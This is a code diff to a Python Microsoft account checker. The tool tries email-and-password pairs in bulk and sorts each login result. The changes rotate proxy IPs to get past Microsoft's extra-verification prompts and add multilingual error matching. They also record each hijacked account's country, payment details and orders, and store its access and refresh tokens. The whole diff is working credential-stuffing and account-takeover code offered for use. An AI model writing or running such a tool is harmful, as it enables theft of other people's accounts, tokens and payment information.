@@ -228,6 +228,23 @@ def _compute_proxy_attempt_timeout(timeout: int, proxy_enabled: bool, attempt_co
     return max(8, min(base_timeout, 15))
 
 
+def _rotate_local_proxy_ip(proxy_url: str | None) -> None:
+    """Yeu cau cong proxy local VPNToProxy doi sang IP US khac ngay lap tuc."""
+    text = str(proxy_url or "").strip()
+    if not text:
+        return
+    try:
+        parsed = urllib.parse.urlparse(text if "://" in text else f"http://{text}")
+        if parsed.hostname in ("127.0.0.1", "localhost") and parsed.port:
+            requests.post(
+                f"http://{parsed.hostname}:{parsed.port}/__rotate_ip",
+                timeout=0.5,
+                proxies={"http": None, "https": None},
+            )
+    except Exception:
+        pass
+
+
 def authenticate_with_retry(
     email: str,
     password: str,
@@ -256,13 +273,18 @@ def authenticate_with_retry(
         LOGIN_WRONG_PASS,
         LOGIN_NOT_EXIST,
         LOGIN_TOO_MANY,
-        LOGIN_HELP_US,
         LOGIN_ACCOUNT_LOCKED,
         LOGIN_NOT_ACCESS_TOKEN,
     }
 
-    total_attempts = max(1, len(attempts))
-    for proxy in attempts:
+    base_attempts = attempts or [None]
+    total_attempts = len(base_attempts)
+    max_help_us_retries = 3
+    help_us_retries = 0
+    idx = 0
+
+    while idx < total_attempts or (proxy_enabled and last_status == LOGIN_HELP_US and help_us_retries < max_help_us_retries):
+        proxy = base_attempts[idx] if idx < total_attempts else base_attempts[idx % total_attempts]
         session = requests.Session()
         configure_requests_session(session)
         proxy_config, proxy_error = _build_requests_proxy(proxy)
@@ -275,7 +297,8 @@ def authenticate_with_retry(
                 session.close()
             except Exception:
                 pass
-            if proxy_enabled and proxy is not None and total_attempts > 1:
+            if proxy_enabled and proxy is not None and (idx + 1) < total_attempts:
+                idx += 1
                 continue
             break
         if proxy_config:
@@ -302,22 +325,29 @@ def authenticate_with_retry(
             final_session = session
             break
 
-        should_retry = (
-            proxy_enabled
-            and status not in non_retry_statuses
-            and _is_retryable_network_error(message)
-        )
-        if not should_retry:
-            try:
-                session.close()
-            except Exception:
-                pass
-            break
-
         try:
             session.close()
         except Exception:
             pass
+
+        # Neu bi HelpUs va dang bat proxy -> doi sang IP khac va thu lai toi da 3 lan
+        if status == LOGIN_HELP_US and proxy_enabled and help_us_retries < max_help_us_retries:
+            help_us_retries += 1
+            next_proxy = base_attempts[(idx + 1) % total_attempts]
+            _rotate_local_proxy_ip(next_proxy)
+            idx += 1
+            continue
+
+        should_retry = (
+            proxy_enabled
+            and status not in non_retry_statuses
+            and status != LOGIN_HELP_US
+            and _is_retryable_network_error(message)
+            and (idx + 1) < total_attempts
+        )
+        if not should_retry:
+            break
+        idx += 1
 
     return final_session, last_status, last_message, last_tokens, last_proxy
 
@@ -452,8 +482,49 @@ def _looks_like_kmsi_page(resp_text: str) -> bool:
     )
 
 
+def _unescape_js_text(raw: str) -> str:
+    text = html.unescape(raw or "")
+    return (
+        text.replace("\\'", "'")
+        .replace('\\"', '"')
+        .replace("\\u0027", "'")
+        .replace("\\u0022", '"')
+        .replace("\\/", "/")
+    )
+
+
+def _extract_server_err_text(response_text: str) -> str:
+    text = response_text or ""
+    m = re.search(r'sErrTxt["\']?\s*:\s*"((?:\\.|[^"\\])*)"', text, re.IGNORECASE)
+    if m:
+        return _unescape_js_text(m.group(1)).strip()
+    m = re.search(r"sErrTxt['\"]?\s*:\s*'((?:\\.|[^'\\])*)'", text, re.IGNORECASE)
+    if m:
+        return _unescape_js_text(m.group(1)).strip()
+    return ""
+
+
+def _extract_meta_or_js_redirect(response_text: str, base_url: str) -> str | None:
+    text = response_text or ""
+    meta = re.search(
+        r'<meta[^>]+http-equiv=["\']refresh["\'][^>]+content=["\'][^"\']*url=([^"\';\s>]+)',
+        text,
+        re.IGNORECASE,
+    )
+    if meta:
+        return urllib.parse.urljoin(base_url, html.unescape(meta.group(1).strip()))
+    js_loc = re.search(
+        r'(?:window\.)?location(?:\.href)?\s*(?:=|\.replace\()\s*["\'](https?://[^"\']+)["\']',
+        text,
+        re.IGNORECASE,
+    )
+    if js_loc:
+        return _unescape_js_text(js_loc.group(1).strip())
+    return None
+
+
 def _categorize_login_response(response_text: str) -> tuple[str | None, str]:
-    text = html.unescape(response_text or "")
+    text = _unescape_js_text(response_text)
     lower = text.lower()
 
     if _contains_any(
@@ -471,13 +542,20 @@ def _categorize_login_response(response_text: str) -> tuple[str | None, str]:
         "too many times with an incorrect account or password",
         "too many incorrect",
         "too many incorrect attempts",
+        "too many signin attempts",
+        "bad user credential or too many signin attempts",
     ):
         return LOGIN_TOO_MANY, "Too many incorrect account/password attempts."
     if _contains_any(
         lower,
         "you've tried to sign in too many times",
         "tried to sign in too many times",
-        "too many times with an incorrect account or password",
+        "too many sign-in attempts",
+        "too many requests",
+        "trop de fois",
+        "muitas vezes",
+        "demasiadas veces",
+        "zu oft",
         "retry later",
     ):
         return LOGIN_TOO_MANY, "Too many sign-in attempts. Retry later."
@@ -487,6 +565,9 @@ def _categorize_login_response(response_text: str) -> tuple[str | None, str]:
         "we couldn't find an account with that username",
         "account doesn't exist",
         "enter a different account",
+        "compte microsoft n'existe pas",
+        "essa conta da microsoft não existe",
+        "esa cuenta de microsoft no existe",
     ):
         return LOGIN_NOT_EXIST, "Microsoft account does not exist."
     if _contains_any(
@@ -496,6 +577,10 @@ def _categorize_login_response(response_text: str) -> tuple[str | None, str]:
         "incorrect password",
         "wrong password",
         "invalid credentials",
+        "mot de passe est incorrect",
+        "senha está incorreta",
+        "contraseña es incorrecta",
+        "kennwort ist falsch",
     ):
         return LOGIN_WRONG_PASS, "Wrong password."
     if _contains_any(
@@ -604,6 +689,8 @@ def request_login_and_token(session: requests.Session, email: str, password: str
                 "redirect_uri": REDIRECT_URI,
                 "scope": requested_scope,
                 "login_hint": email,
+                "mkt": "en-US",
+                "ui_locales": "en-US",
             }
         )
     )
@@ -645,29 +732,44 @@ def request_login_and_token(session: requests.Session, email: str, password: str
         redirect_or_body = login_resp.headers.get("Location") or login_resp.text
 
         if not login_resp.headers.get("Location"):
+            if login_resp.status_code == 429:
+                return LOGIN_TOO_MANY, "Too many sign-in attempts. Retry later.", None
+            if login_resp.status_code >= 500:
+                return LOGIN_ERROR, f"Microsoft sign-in temporarily unavailable (HTTP {login_resp.status_code}).", None
+
             status, message = _categorize_login_response(login_resp.text)
             if status:
                 return status, message, None
 
-            form_match = re.search(r'id="fmHF" action="(.*?)"', login_resp.text, re.IGNORECASE | re.DOTALL)
-            if not form_match:
-                form_match = re.search(r"<form[^>]+action=\"([^\"]+)\"", login_resp.text, re.IGNORECASE | re.DOTALL)
-            if not form_match:
-                return LOGIN_ERROR, "Post-login response did not contain a follow-up form.", None
+            followup_url = _try_extract_form_action(login_resp.text, "fmHF")
+            if followup_url:
+                if not followup_url.startswith("http"):
+                    followup_url = urllib.parse.urljoin("https://login.live.com/", followup_url.lstrip("/"))
 
-            followup_url = html.unescape(form_match.group(1))
-            if not followup_url.startswith("http"):
-                followup_url = urllib.parse.urljoin("https://login.live.com/", followup_url.lstrip("/"))
-
-            lower_url = followup_url.lower()
-            if "update?mkt=" in lower_url or "consent" in lower_url:
-                redirect_or_body = _handle_consent_page(session, followup_url, login_resp.text, timeout)
-            elif "kmsi" in lower_url:
-                redirect_or_body = _handle_kmsi_page(session, followup_url, login_resp.text, timeout)
-            elif "confirm?mkt=" in lower_url or "add?mkt=" in lower_url:
-                return LOGIN_HELP_US, "Additional verification required.", None
+                lower_url = followup_url.lower()
+                if "update?mkt=" in lower_url or "consent" in lower_url:
+                    redirect_or_body = _handle_consent_page(session, followup_url, login_resp.text, timeout)
+                elif "kmsi" in lower_url:
+                    redirect_or_body = _handle_kmsi_page(session, followup_url, login_resp.text, timeout)
+                elif "confirm?mkt=" in lower_url or "add?mkt=" in lower_url:
+                    return LOGIN_HELP_US, "Additional verification required.", None
+                else:
+                    redirect_or_body = _submit_hidden_form(session, followup_url, login_resp.text, timeout)
             else:
-                redirect_or_body = _submit_hidden_form(session, followup_url, login_resp.text, timeout)
+                meta_or_js = _extract_meta_or_js_redirect(login_resp.text, post_url)
+                if meta_or_js:
+                    redirect_or_body = meta_or_js
+                else:
+                    err_txt = _extract_server_err_text(login_resp.text)
+                    if err_txt:
+                        status, message = _categorize_login_response(err_txt)
+                        if status:
+                            return status, message, None
+                        return LOGIN_ERROR, f"Microsoft login error: {_trim_for_error(err_txt)}", None
+                    snippet = _trim_for_error(re.sub(r"<[^>]+>", " ", login_resp.text or ""))
+                    if login_resp.status_code == 400 and snippet:
+                        return LOGIN_TOO_MANY, snippet, None
+                    return LOGIN_ERROR, f"Unexpected post-login response (HTTP {login_resp.status_code}).", None
 
         redirect_or_body, followup_url = _resolve_followup_result(session, redirect_or_body, timeout)
         code = _try_extract_authorization_code(str(redirect_or_body or ""))
@@ -929,16 +1031,7 @@ def worker_main(
 
                     access_token = tokens.get("access_token")
                     refresh_token = tokens.get("refresh_token")
-                    if access_token and refresh_token:
-                        upsert_token_jsonl(
-                            file_path=runtime_config.output.tokens_file,
-                            account=data,
-                            access_token=access_token,
-                            refresh_token=refresh_token,
-                            client_id=runtime_config.client_id,
-                            file_lock=file_lock,
-                        )
-                    else:
+                    if not (access_token and refresh_token):
                         worker_log(log_queue, worker_id, "Khong lay duoc access_token", level="WARN")
                         save_data(
                             _format_output_entry(data, LOGIN_NOT_ACCESS_TOKEN, "Khong lay duoc access_token"),
@@ -993,6 +1086,15 @@ def worker_main(
 
                         line = f"{data} | {country_text} | {payment_info_text} | {orders_text}"
                         save_data(line, file_lock, runtime_config.output.ok_file, log_queue)
+                        # Ghi tokens.jsonl sau khi da lay xong Country + Payment + Orders de giu nguyen day du thong tin
+                        upsert_token_jsonl(
+                            file_path=runtime_config.output.tokens_file,
+                            account=line,
+                            access_token=access_token,
+                            refresh_token=refresh_token,
+                            client_id=runtime_config.client_id,
+                            file_lock=file_lock,
+                        )
 
                     except Exception as exc:
                         if stop_event.is_set():
